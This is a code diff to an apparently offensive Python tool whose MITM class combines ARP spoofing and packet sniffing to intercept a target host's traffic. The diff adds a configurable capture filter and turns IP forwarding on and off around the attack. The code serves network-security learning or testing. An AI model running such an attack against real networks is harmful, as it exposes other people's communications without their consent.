@@ -6,7 +6,6 @@ from . import packetsniff
 from . import utils
 
 
-# TODO: move ip forwarding into here??
 class MITM:
     """Run ARP spoofing and packet sniffing together as a complete MITM attack.
 
@@ -14,6 +13,7 @@ class MITM:
         target: IPv4 address of target host
         iface: network interface to run spoofer and sniffer on
         gateway: default gateway of this client and the target host
+        filter: bpf filter to use in place of default, which filters out this device's traffic and ARP spoofing
     """
 
     def __init__(
@@ -21,10 +21,13 @@ class MITM:
         target: str,
         gateway: str | None = None,
         iface: NetworkInterface | None = None,
+        *,
+        filter: str | None = None,
     ):
         self.target = target
         self.iface = iface if iface is not None else conf.iface
         self.gateway = gateway
+        self.filter = filter or f"ip host {self.target} and ether dst {self.iface.mac}"
 
     def attack(self):
         """Initiate a MITM attack.
@@ -37,10 +40,9 @@ class MITM:
         """
         gateway = self.gateway or utils.get_gateway_address(self.iface)
         spoofer = arpspoof.Spoofer(self.target, gateway, self.iface)
-        # TODO: allow filter to be controlled by caller?
         sniffer = packetsniff.Sniffer(
             self.iface,
-            bpf_filter=f"ip host {self.target} and ether dst {self.iface.mac}",
+            bpf_filter=self.filter,
         )
         print(
             f"starting attack... iface={self.iface.name}, target={self.target}, gateway={gateway}"
@@ -48,14 +50,15 @@ class MITM:
 
         # TODO: extract for more flexibility (use MITM without blocking?)?
         try:
-            print("-> poisoning ARP caches ...")
+            utils.enable_ip_forwarding(enable=True)
+            print("[SITM] Poisoning ARP caches ...")
             spoofer.start()
-            print("-> sniffing: press Ctrl-C to stop")
+            print("[SITM] sniffing: press Ctrl-C to stop")
             sniffer.start()
             sniffer.join()
         except KeyboardInterrupt:
-            print("\n-> cleaning up...")
+            print("\n-> [SITM] Cleaning up... restoring ARP caches")
         finally:
             sniffer.stop()
             spoofer.stop()
-            # TODO: summary?
+            utils.enable_ip_forwarding(enable=False)
